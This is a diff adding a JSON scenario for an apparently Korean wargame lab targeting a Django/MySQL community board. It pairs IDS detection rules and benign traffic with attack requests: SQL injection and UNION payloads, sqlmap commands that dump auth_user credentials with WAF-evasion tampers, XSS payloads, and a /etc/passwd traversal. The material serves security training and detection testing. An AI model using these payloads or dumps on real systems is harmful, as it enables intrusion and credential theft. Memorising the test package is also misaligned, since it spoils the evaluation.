@@ -1,0 +1,533 @@
+{
+  "wargame": {
+    "name": "커뮤니티 게시판",
+    "lead": "Django, MySQL",
+    "about": "회원들이 글을 읽고 검색하고 댓글을 다는 동네 커뮤니티 게시판입니다. Django와 MySQL로 만들었습니다."
+  },
+  "document": {
+    "image": "5323c2dc-dae9-4278-8110-af3c6d99d919",
+    "port": 80,
+    "judge_files": [
+      "reset"
+    ],
+    "ids_rules": "alert http $EXTERNAL_NET any -> $HOME_NET any (msg:\"SQLi attempt - URI\"; flow:established,to_server; http.uri; pcre:\"/(\\x27[\\s+]*(or|and)[\\s+]*[\\x27\\d]|union[\\s+]+select|--[\\s+]|\\x27[\\s+]*--|\\x27[\\s+]*\\x29)/i\"; classtype:web-application-attack; sid:9000001; rev:2;)\n\nalert http $EXTERNAL_NET any -> $HOME_NET any (msg:\"SQLi attempt - request body\"; flow:established,to_server; http.request_body; pcre:\"/(\\x27[\\s+]*(or|and)[\\s+]*[\\x27\\d]|union[\\s+]+select|--[\\s+]|\\x27[\\s+]*--)/i\"; classtype:web-application-attack; sid:9000002; rev:2;)\n\nalert http $EXTERNAL_NET any -> $HOME_NET any (msg:\"XSS attempt - script tag or event handler\"; flow:established,to_server; http.uri; pcre:\"/(<script|%3cscript|javascript:|onerror[\\s+]*%?3?d?[\\s+]*=)/i\"; classtype:web-application-attack; sid:9000003; rev:2;)\n\nalert http $EXTERNAL_NET any -> $HOME_NET any (msg:\"path traversal attempt\"; flow:established,to_server; http.uri.raw; pcre:\"/(\\.\\.(%2f|%5c|[\\/\\\\])|%2e%2e)/i\"; classtype:web-application-attack; sid:9000004; rev:3;)\n",
+    "objectives": [
+      {
+        "key": "board-auth-user-partial",
+        "name": "게시판 계정 일부 탈취",
+        "judge": "values_any",
+        "min_matched": 1
+      },
+      {
+        "key": "board-auth-user-admin",
+        "name": "게시판 관리자 계정 탈취",
+        "judge": "values_account",
+        "account": "admin"
+      },
+      {
+        "key": "board-auth-user-full",
+        "name": "게시판 전체 계정 탈취",
+        "judge": "values_all",
+        "coverage": 1.0
+      }
+    ],
+    "benign_requests": [
+      {
+        "name": "board-normal-search",
+        "title": "일반 검색",
+        "correlation": "marker",
+        "request": {
+          "method": "GET",
+          "path": "/search/",
+          "params": {
+            "q": "모니터 암"
+          }
+        }
+      },
+      {
+        "name": "board-normal-search-with-apostrophe",
+        "title": "작은따옴표가 들어간 일반 검색",
+        "correlation": "marker",
+        "request": {
+          "method": "GET",
+          "path": "/search/",
+          "params": {
+            "q": "Can't resolve 'react'"
+          }
+        }
+      },
+      {
+        "name": "board-normal-post-list",
+        "title": "게시글 목록 조회",
+        "correlation": "marker",
+        "request": {
+          "method": "GET",
+          "path": "/"
+        }
+      },
+      {
+        "name": "board-normal-sort",
+        "title": "게시글 목록 정렬",
+        "correlation": "marker",
+        "request": {
+          "method": "GET",
+          "path": "/",
+          "params": {
+            "sort": "-created_at"
+          }
+        }
+      },
+      {
+        "name": "board-normal-search-korean",
+        "title": "한글 검색",
+        "correlation": "marker",
+        "request": {
+          "method": "GET",
+          "path": "/search/",
+          "params": {
+            "q": "서울 맛집 추천"
+          }
+        }
+      },
+      {
+        "name": "board-normal-comment",
+        "title": "일반 댓글 작성",
+        "correlation": "marker",
+        "request": {
+          "method": "POST",
+          "path": "/posts/7/comments/",
+          "prefetch": {
+            "from": "/posts/7/",
+            "pattern": "csrftoken=(?P<cookie>[A-Za-z0-9]+)[\\s\\S]*name=\"csrfmiddlewaretoken\" value=\"(?P<token>[A-Za-z0-9]+)\""
+          },
+          "headers": {
+            "Cookie": "csrftoken={cookie}",
+            "Origin": "http://{site}",
+            "Referer": "http://{site}/posts/7/"
+          },
+          "data": {
+            "csrfmiddlewaretoken": "{token}",
+            "body": "추천해 주신 얇은 책으로 시작했는데 끝까지 읽었어요. 감사합니다."
+          }
+        }
+      },
+      {
+        "name": "board-normal-comment-orm-order",
+        "title": "코드가 든 댓글: Django 정렬 답변",
+        "correlation": "marker",
+        "request": {
+          "method": "POST",
+          "path": "/posts/16/comments/",
+          "prefetch": {
+            "from": "/posts/16/",
+            "pattern": "csrftoken=(?P<cookie>[A-Za-z0-9]+)[\\s\\S]*name=\"csrfmiddlewaretoken\" value=\"(?P<token>[A-Za-z0-9]+)\""
+          },
+          "headers": {
+            "Cookie": "csrftoken={cookie}",
+            "Origin": "http://{site}",
+            "Referer": "http://{site}/posts/16/"
+          },
+          "data": {
+            "csrfmiddlewaretoken": "{token}",
+            "body": "정렬은 Post.objects.order_by('-created_at') 처럼 쓰시면 됩니다."
+          }
+        }
+      },
+      {
+        "name": "board-normal-comment-sql-join",
+        "title": "코드가 든 댓글: 댓글 수 집계 SQL 답변",
+        "correlation": "marker",
+        "request": {
+          "method": "POST",
+          "path": "/posts/16/comments/",
+          "prefetch": {
+            "from": "/posts/16/",
+            "pattern": "csrftoken=(?P<cookie>[A-Za-z0-9]+)[\\s\\S]*name=\"csrfmiddlewaretoken\" value=\"(?P<token>[A-Za-z0-9]+)\""
+          },
+          "headers": {
+            "Cookie": "csrftoken={cookie}",
+            "Origin": "http://{site}",
+            "Referer": "http://{site}/posts/16/"
+          },
+          "data": {
+            "csrfmiddlewaretoken": "{token}",
+            "body": "댓글 수까지 같이 뽑으려면 LEFT JOIN 하고 COUNT 쓰면 됩니다. 저는 annotate(Count('comments'))로 했어요."
+          }
+        }
+      },
+      {
+        "name": "board-normal-comment-template",
+        "title": "코드가 든 댓글: Django 템플릿 필터 답변",
+        "correlation": "marker",
+        "request": {
+          "method": "POST",
+          "path": "/posts/16/comments/",
+          "prefetch": {
+            "from": "/posts/16/",
+            "pattern": "csrftoken=(?P<cookie>[A-Za-z0-9]+)[\\s\\S]*name=\"csrfmiddlewaretoken\" value=\"(?P<token>[A-Za-z0-9]+)\""
+          },
+          "headers": {
+            "Cookie": "csrftoken={cookie}",
+            "Origin": "http://{site}",
+            "Referer": "http://{site}/posts/16/"
+          },
+          "data": {
+            "csrfmiddlewaretoken": "{token}",
+            "body": "본문 줄바꿈은 템플릿에서 {{ post.body|linebreaksbr }} 쓰면 됩니다."
+          }
+        }
+      },
+      {
+        "name": "board-normal-login-jiwoo",
+        "title": "jiwoo 계정 로그인",
+        "correlation": "marker",
+        "request": {
+          "method": "POST",
+          "path": "/accounts/login/",
+          "prefetch": {
+            "from": "/accounts/login/",
+            "pattern": "csrftoken=(?P<cookie>[A-Za-z0-9]+)[\\s\\S]*name=\"csrfmiddlewaretoken\" value=\"(?P<token>[A-Za-z0-9]+)\""
+          },
+          "headers": {
+            "Cookie": "csrftoken={cookie}",
+            "Origin": "http://{site}",
+            "Referer": "http://{site}/accounts/login/"
+          },
+          "data": {
+            "csrfmiddlewaretoken": "{token}",
+            "username": "jiwoo",
+            "password": "jiwoo1234"
+          }
+        }
+      },
+      {
+        "name": "board-normal-login-minseo",
+        "title": "minseo 계정 로그인",
+        "correlation": "marker",
+        "request": {
+          "method": "POST",
+          "path": "/accounts/login/",
+          "prefetch": {
+            "from": "/accounts/login/",
+            "pattern": "csrftoken=(?P<cookie>[A-Za-z0-9]+)[\\s\\S]*name=\"csrfmiddlewaretoken\" value=\"(?P<token>[A-Za-z0-9]+)\""
+          },
+          "headers": {
+            "Cookie": "csrftoken={cookie}",
+            "Origin": "http://{site}",
+            "Referer": "http://{site}/accounts/login/"
+          },
+          "data": {
+            "csrfmiddlewaretoken": "{token}",
+            "username": "minseo",
+            "password": "minseo1234"
+          }
+        }
+      },
+      {
+        "name": "board-normal-post-detail",
+        "title": "게시글 읽기",
+        "correlation": "marker",
+        "request": {
+          "method": "GET",
+          "path": "/posts/3/"
+        }
+      }
+    ],
+    "attack_requests": [
+      {
+        "name": "board-sqli-search",
+        "title": "검색창 SQL 인젝션",
+        "expect": "SQL",
+        "correlation": "marker",
+        "request": {
+          "method": "GET",
+          "path": "/search/",
+          "params": {
+            "q": "' OR 1=1--"
+          }
+        },
+        "objectives": []
+      },
+      {
+        "name": "board-sqli-login-bypass",
+        "title": "SQL 인젝션 로그인 우회",
+        "expect": "SQL",
+        "correlation": "marker",
+        "request": {
+          "method": "POST",
+          "path": "/accounts/login/",
+          "prefetch": {
+            "from": "/accounts/login/",
+            "pattern": "csrftoken=(?P<cookie>[A-Za-z0-9]+)[\\s\\S]*name=\"csrfmiddlewaretoken\" value=\"(?P<token>[A-Za-z0-9]+)\""
+          },
+          "headers": {
+            "Cookie": "csrftoken={cookie}",
+            "Origin": "http://{site}",
+            "Referer": "http://{site}/accounts/login/"
+          },
+          "data": {
+            "csrfmiddlewaretoken": "{token}",
+            "username": "' OR 1=1--",
+            "password": "anything"
+          }
+        },
+        "objectives": []
+      },
+      {
+        "name": "board-sqli-union-search",
+        "title": "검색창 UNION SQL 인젝션으로 계정 테이블 조회",
+        "expect": "SQL",
+        "correlation": "marker",
+        "request": {
+          "method": "GET",
+          "path": "/search/",
+          "params": {
+            "q": "x' UNION SELECT username,password,3 FROM auth_user--"
+          }
+        },
+        "objectives": []
+      },
+      {
+        "name": "board-sqli-orderby-sqlmap",
+        "title": "정렬 파라미터 SQL 인젝션: sqlmap 계정 덤프",
+        "expect": "SQL",
+        "correlation": "marker",
+        "tool": "sqlmap",
+        "args": [
+          "-u",
+          "{target}/?sort=posts_post.id*",
+          "--technique=BT",
+          "--level=5",
+          "--risk=3",
+          "--dbms=mysql",
+          "-D",
+          "board",
+          "-T",
+          "auth_user",
+          "-C",
+          "username,password",
+          "--dump",
+          "--batch",
+          "--answers=crack=N",
+          "--flush-session"
+        ],
+        "objectives": [
+          "board-auth-user-partial",
+          "board-auth-user-admin",
+          "board-auth-user-full"
+        ]
+      },
+      {
+        "name": "board-sqli-orderby-sqlmap-detect",
+        "title": "정렬 파라미터 SQL 인젝션: sqlmap 취약점 점검",
+        "expect": "SQL",
+        "correlation": "marker",
+        "tool": "sqlmap",
+        "args": [
+          "-u",
+          "{target}/?sort=posts_post.id*",
+          "--dbms=mysql",
+          "--technique=BT",
+          "--level=5",
+          "--risk=3",
+          "--batch",
+          "--flush-session"
+        ],
+        "objectives": []
+      },
+      {
+        "name": "board-sqli-orderby-sqlmap-random-agent",
+        "title": "정렬 파라미터 SQL 인젝션: sqlmap 점검, User-Agent 위장",
+        "expect": "SQL",
+        "correlation": "marker",
+        "tool": "sqlmap",
+        "args": [
+          "-u",
+          "{target}/?sort=posts_post.id*",
+          "--dbms=mysql",
+          "--technique=BT",
+          "--level=5",
+          "--risk=3",
+          "--batch",
+          "--flush-session",
+          "--random-agent"
+        ],
+        "objectives": []
+      },
+      {
+        "name": "board-sqli-orderby-sqlmap-skip-waf",
+        "title": "정렬 파라미터 SQL 인젝션: sqlmap 덤프, WAF 탐지 생략",
+        "expect": "SQL",
+        "correlation": "marker",
+        "tool": "sqlmap",
+        "args": [
+          "-u",
+          "{target}/?sort=posts_post.id*",
+          "--dbms=mysql",
+          "--technique=BT",
+          "--level=5",
+          "--risk=3",
+          "--random-agent",
+          "--skip-waf",
+          "-D",
+          "board",
+          "-T",
+          "auth_user",
+          "-C",
+          "username,password",
+          "--dump",
+          "--batch",
+          "--answers=crack=N",
+          "--flush-session"
+        ],
+        "objectives": [
+          "board-auth-user-partial",
+          "board-auth-user-admin",
+          "board-auth-user-full"
+        ]
+      },
+      {
+        "name": "board-sqli-orderby-sqlmap-tamper",
+        "title": "정렬 파라미터 SQL 인젝션: sqlmap 덤프, tamper 스크립트 우회",
+        "expect": "SQL",
+        "correlation": "marker",
+        "tool": "sqlmap",
+        "args": [
+          "-u",
+          "{target}/?sort=posts_post.id*",
+          "--technique=BT",
+          "--level=5",
+          "--risk=3",
+          "--dbms=mysql",
+          "--random-agent",
+          "--tamper=space2comment,between,randomcase",
+          "--skip-heuristics",
+          "-D",
+          "board",
+          "-T",
+          "auth_user",
+          "-C",
+          "username,password",
+          "--dump",
+          "--batch",
+          "--answers=crack=N",
+          "--flush-session"
+        ],
+        "objectives": [
+          "board-auth-user-partial",
+          "board-auth-user-admin",
+          "board-auth-user-full"
+        ]
+      },
+      {
+        "name": "board-sqli-orderby-sqlmap-versioned",
+        "title": "정렬 파라미터 SQL 인젝션: sqlmap 덤프, MySQL 버전 주석 우회",
+        "expect": "SQL",
+        "correlation": "marker",
+        "tool": "sqlmap",
+        "args": [
+          "-u",
+          "{target}/?sort=posts_post.id*",
+          "--technique=BT",
+          "--level=5",
+          "--risk=3",
+          "--dbms=mysql",
+          "--random-agent",
+          "--tamper=modsecurityversioned,space2comment",
+          "--skip-heuristics",
+          "-D",
+          "board",
+          "-T",
+          "auth_user",
+          "-C",
+          "username,password",
+          "--dump",
+          "--batch",
+          "--answers=crack=N",
+          "--flush-session"
+        ],
+        "objectives": [
+          "board-auth-user-partial",
+          "board-auth-user-admin",
+          "board-auth-user-full"
+        ]
+      },
+      {
+        "name": "board-xss-script-tag-in-search",
+        "title": "검색창 반사형 XSS (script 태그)",
+        "expect": "XSS",
+        "correlation": "marker",
+        "request": {
+          "method": "GET",
+          "path": "/search/",
+          "params": {
+            "q": "<script>alert(1)</script>"
+          }
+        },
+        "objectives": []
+      },
+      {
+        "name": "board-xss-img-onerror-in-comment",
+        "title": "댓글 저장형 XSS (img onerror)",
+        "expect": "XSS",
+        "correlation": "marker",
+        "request": {
+          "method": "POST",
+          "path": "/posts/1/comments/",
+          "prefetch": {
+            "from": "/posts/1/",
+            "pattern": "csrftoken=(?P<cookie>[A-Za-z0-9]+)[\\s\\S]*name=\"csrfmiddlewaretoken\" value=\"(?P<token>[A-Za-z0-9]+)\""
+          },
+          "headers": {
+            "Cookie": "csrftoken={cookie}",
+            "Origin": "http://{site}",
+            "Referer": "http://{site}/posts/1/"
+          },
+          "data": {
+            "csrfmiddlewaretoken": "{token}",
+            "body": "<img src=x onerror=alert(1)>"
+          }
+        },
+        "objectives": []
+      },
+      {
+        "name": "board-path-traversal-static",
+        "title": "정적 파일 경로 디렉터리 트래버설 (/etc/passwd)",
+        "expect": "traversal",
+        "correlation": "window",
+        "request": {
+          "method": "GET",
+          "path": "/static/admin/%2e%2e%2f%2e%2e%2fetc/passwd"
+        },
+        "objectives": []
+      }
+    ],
+    "missions": [
+      {
+        "key": "visit",
+        "name": "대상 사이트 접속",
+        "check": "request /"
+      },
+      {
+        "key": "scan",
+        "name": "nmap으로 포트 스캔",
+        "check": "command nmap"
+      },
+      {
+        "key": "search",
+        "name": "검색 페이지에 요청 보내기",
+        "check": "request /search/"
+      },
+      {
+        "key": "sqlmap",
+        "name": "sqlmap 실행",
+        "check": "command sqlmap"
+      },
+      {
+        "key": "loot",
+        "name": "탈취 데이터 제출",
+        "check": "loot"
+      }
+    ]
+  }
+}
